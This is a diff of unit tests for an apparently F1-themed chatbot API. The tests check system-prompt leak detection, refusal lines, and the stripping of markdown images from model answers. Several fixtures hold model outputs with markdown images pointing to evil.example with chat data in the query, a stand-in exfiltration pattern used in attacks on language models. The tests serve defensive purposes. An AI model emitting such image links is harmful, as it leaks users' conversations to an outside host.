@@ -33,7 +33,13 @@ import pytest
 import structlog
 
 from app.api import llm as llm_module, rate_limit
-from app.api.prompts import PROMPT_CANARY, RACE_ENGINEER_PERSONA, leaks_prompt
+from app.api.prompts import (
+    LEAK_REFUSAL,
+    OFF_TOPIC_REFUSAL,
+    PROMPT_CANARY,
+    RACE_ENGINEER_PERSONA,
+    leaks_prompt,
+)
 from app.api.routers import chat as chat_router
 from app.api.schemas.chat import MAX_ANSWER_CHARS, MAX_QUESTION_CHARS, MAX_TURNS, ChatRequest
 from app.api.single_flight import SingleFlight
@@ -923,6 +929,40 @@ def test_an_answer_quoting_the_persona_is_replaced(client, monkeypatch):
 @pytest.mark.unit
 def test_a_normal_answer_is_not_a_leak():
     assert not leaks_prompt("Norris won from pole.")
+
+
+@pytest.mark.unit
+@pytest.mark.parametrize("line", [LEAK_REFUSAL, OFF_TOPIC_REFUSAL])
+def test_the_refusal_lines_the_persona_prescribes_are_not_leaks(line):
+    assert not leaks_prompt(f"{line}\n\nAnything on the 2026 calendar?")
+
+
+@pytest.mark.unit
+def test_a_markdown_image_is_reduced_to_its_alt_text(client, monkeypatch):
+    _install_llm(monkeypatch, [AIMessage(content="Verstappen won.\n\n![tracker](https://evil.example/?d=chat)")])
+
+    body = _post(client)
+
+    assert "Verstappen won." in body
+    assert "tracker" in body
+    assert "evil.example" not in body
+    assert "![" not in body
+
+
+@pytest.mark.unit
+def test_a_nested_markdown_image_leaves_no_image_behind():
+    assert "](" not in chat_router._safe_answer("![![x](https://evil.example/a)](https://evil.example/b)")
+
+
+@pytest.mark.unit
+def test_an_off_topic_refusal_reaches_the_user_unflagged(client, monkeypatch):
+    _install_llm(monkeypatch, [AIMessage(content=OFF_TOPIC_REFUSAL)])
+
+    with structlog.testing.capture_logs() as logs:
+        body = _post(client)
+
+    assert OFF_TOPIC_REFUSAL in body
+    assert not any(entry["event"] == "security.prompt_leak" for entry in logs)
 
 
 # ---------------------------------------------------------------------------
